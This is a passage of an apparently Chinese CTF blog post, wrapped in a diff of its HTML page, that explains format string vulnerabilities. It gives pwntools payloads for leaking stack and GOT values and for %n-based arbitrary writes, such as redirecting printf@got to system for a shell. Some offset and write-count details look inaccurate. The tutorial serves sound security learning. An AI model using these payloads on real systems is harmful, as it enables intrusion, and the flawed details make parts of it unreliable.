@@ -1,0 +1,476 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>Pwn fmtstr | Huayi</title><meta name="author" content="Huayi"><meta name="copyright" content="Huayi"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="攻击原理 格式化字符串漏洞概述 格式化字符串漏洞（Format String Vulnerability） 是一种常见的漏洞类型，主要出现在使用格式化输出函数（如 printf、sprintf、fprintf 等）时，如果用户输入直接作为格式化字符串参数，攻击者可以通过构造特殊的格式化字符串来实现内存泄露和任意地址写。 漏洞产生原因 正常情况下，格式化函数应该这样使用： 1printf(&amp;quot">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Pwn fmtstr">
+<meta property="og:url" content="http://blog.huaeryi.top/2026/01/21/Pwn-fmtstr/index.html">
+<meta property="og:site_name" content="Huayi">
+<meta property="og:description" content="攻击原理 格式化字符串漏洞概述 格式化字符串漏洞（Format String Vulnerability） 是一种常见的漏洞类型，主要出现在使用格式化输出函数（如 printf、sprintf、fprintf 等）时，如果用户输入直接作为格式化字符串参数，攻击者可以通过构造特殊的格式化字符串来实现内存泄露和任意地址写。 漏洞产生原因 正常情况下，格式化函数应该这样使用： 1printf(&amp;quot">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="http://blog.huaeryi.top/image/sheep.png">
+<meta property="article:published_time" content="2026-01-21T03:58:09.000Z">
+<meta property="article:modified_time" content="2026-01-26T03:46:10.686Z">
+<meta property="article:author" content="Huayi">
+<meta property="article:tag" content="pwn">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="http://blog.huaeryi.top/image/sheep.png"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "Pwn fmtstr",
+  "url": "http://blog.huaeryi.top/2026/01/21/Pwn-fmtstr/",
+  "image": "http://blog.huaeryi.top/image/sheep.png",
+  "datePublished": "2026-01-21T03:58:09.000Z",
+  "dateModified": "2026-01-26T03:46:10.686Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "Huayi",
+      "url": "http://blog.huaeryi.top"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/image/sheep.png"><link rel="canonical" href="http://blog.huaeryi.top/2026/01/21/Pwn-fmtstr/index.html"><link rel="preconnect" href="//cdn.jsdelivr.net"/><link rel="preconnect" href="//busuanzi.ibruce.info"/><link rel="stylesheet" href="/css/index.css"><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@fortawesome/fontawesome-free/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!false && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      const activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#0d0d0d')
+        }
+      }
+      const activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#ffffff')
+        }
+      }
+
+      btf.activateDarkMode = activateDarkMode
+      btf.activateLightMode = activateLightMode
+
+      const theme = saveToLocal.get('theme')
+    
+          theme === 'dark' ? activateDarkMode() : theme === 'light' ? activateLightMode() : null
+        
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.xml","preload":false,"top_n_per_article":1,"unescape":false,"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":200,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: undefined,
+  lightbox: 'null',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.jsdelivr.net/npm/@egjs/infinitegrid/dist/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: false,
+  percent: {
+    toc: true,
+    rightside: true,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: 'Pwn fmtstr',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><meta name="generator" content="Hexo 6.1.0"><link rel="alternate" href="/atom.xml" title="Huayi" type="application/atom+xml">
+</head><body><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/image/sheep.png" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">101</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">40</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">18</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" style="background-image: url(/image/background.png);"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><img class="site-icon" src="/image/sheep.png" alt="Logo"><span class="site-name">Huayi</span></a><a class="nav-page-title" href="/"><span class="site-name">Pwn fmtstr</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 首页</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">Pwn fmtstr</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-01-21T03:58:09.000Z" title="发表于 2026-01-21 11:58:09">2026-01-21</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-01-26T03:46:10.686Z" title="更新于 2026-01-26 11:46:10">2026-01-26</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/CTF/">CTF</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">2.7k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>10分钟</span></span><span class="post-meta-separator">|</span><span class="post-meta-pv-cv" id="" data-flag-title=""><i class="far fa-eye fa-fw post-meta-icon"></i><span class="post-meta-label">浏览量:</span><span id="busuanzi_value_page_pv"><i class="fa-solid fa-spinner fa-spin"></i></span></span></div></div></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><h2 id="攻击原理-4">攻击原理</h2>
+<h3 id="格式化字符串漏洞概述">格式化字符串漏洞概述</h3>
+<p><strong>格式化字符串漏洞（Format String Vulnerability）</strong> 是一种常见的漏洞类型，主要出现在使用格式化输出函数（如 <code>printf</code>、<code>sprintf</code>、<code>fprintf</code> 等）时，如果用户输入直接作为格式化字符串参数，攻击者可以通过构造特殊的格式化字符串来实现内存泄露和任意地址写。</p>
+<h3 id="漏洞产生原因">漏洞产生原因</h3>
+<p>正常情况下，格式化函数应该这样使用：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%s&quot;</span>, user_input);  <span class="comment">// 正确：格式化字符串和参数分离</span></span><br></pre></td></tr></table></figure>
+<p>但存在漏洞的代码可能是：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">printf</span>(user_input);  <span class="comment">// 错误：用户输入直接作为格式化字符串</span></span><br><span class="line"><span class="comment">// 或</span></span><br><span class="line"><span class="built_in">printf</span>(user_input, arg1, arg2);  <span class="comment">// 错误：用户输入作为格式化字符串</span></span><br></pre></td></tr></table></figure>
+<p>当用户输入包含格式化字符（如 <code>%x</code>、<code>%p</code>、<code>%s</code>、<code>%n</code>）时，程序会按照格式化字符串的规则解析参数，导致安全问题。</p>
+<h3 id="格式化字符串的栈布局">格式化字符串的栈布局</h3>
+<p>当调用 <code>printf(format, arg1, arg2, ...)</code> 时，参数在栈上的布局如下（32位系统）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">高地址</span><br><span class="line">+------------------+</span><br><span class="line">|   arg2            |  ← 第3个参数（从右到左）</span><br><span class="line">+------------------+</span><br><span class="line">|   arg1            |  ← 第2个参数</span><br><span class="line">+------------------+</span><br><span class="line">|   format          |  ← 第1个参数（格式化字符串）</span><br><span class="line">+------------------+</span><br><span class="line">|   返回地址        |</span><br><span class="line">+------------------+</span><br><span class="line">|   保存的ebp       |</span><br><span class="line">+------------------+</span><br><span class="line">|   局部变量        |</span><br><span class="line">+------------------+</span><br><span class="line">低地址</span><br></pre></td></tr></table></figure>
+<p><strong>关键点</strong>：格式化字符串函数会从栈上读取参数，如果格式化字符串中指定的参数数量超过实际提供的参数数量，函数会继续从栈上读取数据。</p>
+<h3 id="泄露内存的原理">泄露内存的原理</h3>
+<h4 id="使用-x、-p、-s-泄露">使用 %x、%p、%s 泄露</h4>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%x&quot;</span>);  <span class="comment">// 没有提供参数，会从栈上读取4字节并打印</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%p&quot;</span>);  <span class="comment">// 打印指针值</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%s&quot;</span>);  <span class="comment">// 将栈上的值当作地址，读取该地址的字符串</span></span><br></pre></td></tr></table></figure>
+<p><strong>示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> user_input[<span class="number">100</span>];</span><br><span class="line">gets(user_input);  <span class="comment">// 用户输入 &quot;%x %x %x&quot;</span></span><br><span class="line"><span class="built_in">printf</span>(user_input);  <span class="comment">// 会打印栈上的3个值</span></span><br></pre></td></tr></table></figure>
+<p><strong>64位系统注意</strong>：前6个参数通过寄存器传递（rdi, rsi, rdx, rcx, r8, r9），格式化字符串在 rdi，第一个参数在 rsi。要泄露栈上的值，需要使用 <code>%7$p</code> 这样的位置参数。</p>
+<h3 id="任意地址写的原理">任意地址写的原理</h3>
+<h4 id="n-系列格式化字符">%n 系列格式化字符</h4>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><strong>%n</strong>：将已输出的字符数写入到对应参数指向的地址（32位写入4字节，64位写入8字节）</p>
+</li>
+<li class="lvl-2">
+<p><strong>%hn</strong>：写入2字节（half word）</p>
+</li>
+<li class="lvl-2">
+<p><strong>%hhn</strong>：写入1字节（half half word）</p>
+</li>
+</ul>
+<p><strong>示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">int</span> count;</span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;hello%n&quot;</span>, &amp;count);  <span class="comment">// count = 5（&quot;hello&quot;的长度）</span></span><br></pre></td></tr></table></figure>
+<h4 id="利用-n-实现任意地址写">利用 %n 实现任意地址写</h4>
+<p>通过构造格式化字符串，可以：</p>
+<ol>
+<li class="lvl-3">
+<p>控制写入的地址（通过栈上的某个值）</p>
+</li>
+<li class="lvl-3">
+<p>控制写入的值（通过控制输出的字符数）</p>
+</li>
+</ol>
+<p><strong>32位系统示例</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">char</span> format[<span class="number">100</span>];</span><br><span class="line"><span class="type">int</span> *target_addr = <span class="number">0x0804A000</span>;  <span class="comment">// 目标地址</span></span><br><span class="line"><span class="built_in">sprintf</span>(format, <span class="string">&quot;%%%dc%%n&quot;</span>, <span class="number">0x4141</span>);  <span class="comment">// 输出0x4141个字符，然后%n写入</span></span><br><span class="line"><span class="built_in">printf</span>(format, target_addr);  <span class="comment">// 将0x4141写入target_addr</span></span><br></pre></td></tr></table></figure>
+<p><strong>关键技巧</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p>使用位置参数（如 <code>%10$n</code>）指定要写入的地址</p>
+</li>
+<li class="lvl-2">
+<p>使用 <code>%c</code> 或 <code>%x</code> 控制输出的字符数</p>
+</li>
+<li class="lvl-2">
+<p>对于大数值，可以分多次写入（先写低字节，再写高字节）</p>
+</li>
+</ul>
+<h3 id="64位系统的特殊处理">64位系统的特殊处理</h3>
+<p>64位系统中，前6个参数通过寄存器传递：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><code>rdi</code>：格式化字符串</p>
+</li>
+<li class="lvl-2">
+<p><code>rsi</code>：第一个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>rdx</code>：第二个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>rcx</code>：第三个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>r8</code>：第四个参数</p>
+</li>
+<li class="lvl-2">
+<p><code>r9</code>：第五个参数</p>
+</li>
+<li class="lvl-2">
+<p>第7个参数开始才在栈上</p>
+</li>
+</ul>
+<p><strong>泄露栈上的值</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%7$p&quot;</span>);  <span class="comment">// 泄露第7个参数（栈上的第一个值）</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%8$p&quot;</span>);  <span class="comment">// 泄露第8个参数</span></span><br></pre></td></tr></table></figure>
+<p><strong>写入栈上的地址</strong>：</p>
+<figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 需要将目标地址放在栈上（第7个参数位置）</span></span><br><span class="line"><span class="built_in">printf</span>(<span class="string">&quot;%7$n&quot;</span>);  <span class="comment">// 写入到第7个参数指向的地址</span></span><br></pre></td></tr></table></figure>
+<h3 id="攻击流程">攻击流程</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露内存</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">使用 <code>%p</code>、<code>%x</code> 泄露栈上的值</li>
+<li class="lvl-5">使用 <code>%s</code> 泄露指针指向的内容</li>
+<li class="lvl-5">泄露关键地址（如 libc 地址、栈地址）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>任意地址写</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">构造格式化字符串，将目标地址放在栈上</li>
+<li class="lvl-5">使用 <code>%n</code> 系列格式化字符写入值</li>
+<li class="lvl-5">可以修改 GOT 表、函数指针等</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>获取 shell</strong>：</p>
+<ul class="lvl-2">
+<li class="lvl-5">修改 GOT 表项（如将 <code>printf@got</code> 改为 <code>system</code>）</li>
+<li class="lvl-5">修改返回地址</li>
+<li class="lvl-5">修改函数指针</li>
+</ul>
+</li>
+</ol>
+<h3 id="常见利用场景">常见利用场景</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>泄露 libc 地址</strong>：通过 <code>%s</code> 泄露 GOT 表中的函数地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>修改 GOT 表</strong>：将 <code>printf@got</code> 改为 <code>system</code>，然后传入 <code>/bin/sh</code></p>
+</li>
+<li class="lvl-3">
+<p><strong>修改返回地址</strong>：直接修改栈上的返回地址</p>
+</li>
+<li class="lvl-3">
+<p><strong>修改函数指针</strong>：修改程序中的函数指针，劫持控制流</p>
+</li>
+</ol>
+<h2 id="例题-4">例题</h2>
+<h2 id="思路总结-4">思路总结</h2>
+<p>格式化字符串漏洞的利用主要分为两个方向：<strong>泄露内存</strong>和<strong>任意地址写</strong>。核心思路是通过构造特殊的格式化字符串，利用格式化函数的参数解析机制实现攻击。</p>
+<h3 id="攻击步骤-4">攻击步骤</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>识别漏洞</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">寻找 <code>printf</code>、<code>sprintf</code>、<code>fprintf</code> 等格式化函数</li>
+<li class="lvl-5">检查用户输入是否直接作为格式化字符串参数</li>
+<li class="lvl-5">使用 <code>%p</code>、<code>%x</code> 等测试是否能泄露栈上的值</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>泄露关键信息</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">泄露栈地址（用于后续写入）</li>
+<li class="lvl-5">泄露 libc 地址（计算 system、/bin/sh 地址）</li>
+<li class="lvl-5">泄露程序基地址（如果开启 PIE）</li>
+</ul>
+</li>
+<li class="lvl-3">
+<p><strong>构造任意地址写</strong></p>
+<ul class="lvl-2">
+<li class="lvl-5">确定目标地址（GOT 表、返回地址等）</li>
+<li class="lvl-5">构造格式化字符串实现写入</li>
+<li class="lvl-5">执行攻击（如调用 system）</li>
+</ul>
+</li>
+</ol>
+<h3 id="泄露内存的方法">泄露内存的方法</h3>
+<h4 id="32位系统">32位系统</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 泄露栈上的值</span></span><br><span class="line">payload = <span class="string">&quot;%x&quot;</span> * <span class="number">10</span>  <span class="comment"># 泄露10个栈上的值</span></span><br><span class="line">payload = <span class="string">&quot;%p&quot;</span> * <span class="number">10</span>  <span class="comment"># 以指针格式泄露</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用位置参数精确泄露</span></span><br><span class="line">payload = <span class="string">&quot;%7$p&quot;</span>     <span class="comment"># 泄露第7个参数（栈上的值）</span></span><br><span class="line">payload = <span class="string">&quot;%8$p&quot;</span>     <span class="comment"># 泄露第8个参数</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露指针指向的内容</span></span><br><span class="line">payload = <span class="string">&quot;%7$s&quot;</span>     <span class="comment"># 将第7个参数当作地址，读取字符串</span></span><br></pre></td></tr></table></figure>
+<h4 id="64位系统">64位系统</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 前6个参数在寄存器中，从第7个开始才在栈上</span></span><br><span class="line">payload = <span class="string">&quot;%7$p&quot;</span>     <span class="comment"># 泄露栈上的第一个值</span></span><br><span class="line">payload = <span class="string">&quot;%8$p&quot;</span>     <span class="comment"># 泄露栈上的第二个值</span></span><br><span class="line">payload = <span class="string">&quot;%9$s&quot;</span>     <span class="comment"># 泄露指针指向的内容</span></span><br></pre></td></tr></table></figure>
+<h4 id="实际利用示例">实际利用示例</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 泄露 GOT 表中的地址</span></span><br><span class="line">payload = <span class="string">b&#x27;%8$s&#x27;</span>    <span class="comment"># 假设 printf@got 在第8个参数位置</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(elf.got[<span class="string">&#x27;printf&#x27;</span>])</span><br><span class="line"></span><br><span class="line">io.sendline(payload)</span><br><span class="line">leaked_addr = u32(io.recv(<span class="number">4</span>))  <span class="comment"># 接收泄露的地址</span></span><br><span class="line">libc_base = leaked_addr - libc.symbols[<span class="string">&#x27;printf&#x27;</span>]</span><br></pre></td></tr></table></figure>
+<h3 id="任意地址写的方法">任意地址写的方法</h3>
+<h4 id="使用-n-写入">使用 %n 写入</h4>
+<p><strong>%n 系列格式化字符</strong>：</p>
+<ul class="lvl-0">
+<li class="lvl-2">
+<p><code>%n</code>：写入4字节（32位）或8字节（64位）</p>
+</li>
+<li class="lvl-2">
+<p><code>%hn</code>：写入2字节</p>
+</li>
+<li class="lvl-2">
+<p><code>%hhn</code>：写入1字节</p>
+</li>
+</ul>
+<h4 id="32位系统写入">32位系统写入</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 方法1：直接写入（小数值）</span></span><br><span class="line">target_addr = <span class="number">0x0804A000</span></span><br><span class="line">value = <span class="number">0x4141</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 构造格式化字符串</span></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value&#125;</span>c%7$n&quot;</span>.encode()</span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr)</span><br><span class="line"><span class="comment"># 输出 value 个字符，然后 %n 写入到 target_addr</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 方法2：分两次写入（大数值）</span></span><br><span class="line"><span class="comment"># 先写低2字节，再写高2字节</span></span><br><span class="line">target_addr = <span class="number">0x0804A000</span></span><br><span class="line">value = <span class="number">0x41424344</span></span><br><span class="line"></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value &amp; <span class="number">0xffff</span>&#125;</span>c%7$hn&quot;</span>.encode()  <span class="comment"># 写入低2字节</span></span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr)</span><br><span class="line">payload += <span class="string">f&quot;%<span class="subst">&#123;(value &gt;&gt; <span class="number">16</span>) &amp; <span class="number">0xffff</span>&#125;</span>c%8$hn&quot;</span>.encode()  <span class="comment"># 写入高2字节</span></span><br><span class="line">payload = payload.ljust(<span class="number">16</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p32(target_addr + <span class="number">2</span>)</span><br></pre></td></tr></table></figure>
+<h4 id="64位系统写入">64位系统写入</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 64位需要将目标地址放在栈上</span></span><br><span class="line">target_addr = <span class="number">0x601000</span></span><br><span class="line">value = <span class="number">0x4141</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 将目标地址放在栈上（第7个参数位置）</span></span><br><span class="line">payload = <span class="string">f&quot;%<span class="subst">&#123;value&#125;</span>c%7$n&quot;</span>.encode()</span><br><span class="line">payload = payload.ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p64(target_addr)</span><br></pre></td></tr></table></figure>
+<h4 id="使用-pwntools-的-fmtstr-payload">使用 pwntools 的 fmtstr_payload</h4>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 自动构造格式化字符串 payload</span></span><br><span class="line"><span class="comment"># fmtstr_payload(offset, &#123;address: value&#125;, write_size=&#x27;byte&#x27;)</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;elf.got[<span class="string">&#x27;printf&#x27;</span>]: system_addr&#125;)</span><br><span class="line"><span class="comment"># offset=7 表示目标地址在第7个参数位置</span></span><br><span class="line"><span class="comment"># 将 printf@got 的值改为 system_addr</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 写入大小选项</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;byte&#x27;</span>)   <span class="comment"># 1字节</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;short&#x27;</span>)  <span class="comment"># 2字节</span></span><br><span class="line">payload = fmtstr_payload(<span class="number">7</span>, &#123;addr: value&#125;, write_size=<span class="string">&#x27;int&#x27;</span>)    <span class="comment"># 4字节（32位）或8字节（64位）</span></span><br></pre></td></tr></table></figure>
+<h3 id="关键技巧-3">关键技巧</h3>
+<ol>
+<li class="lvl-3">
+<p><strong>确定偏移位置</strong></p>
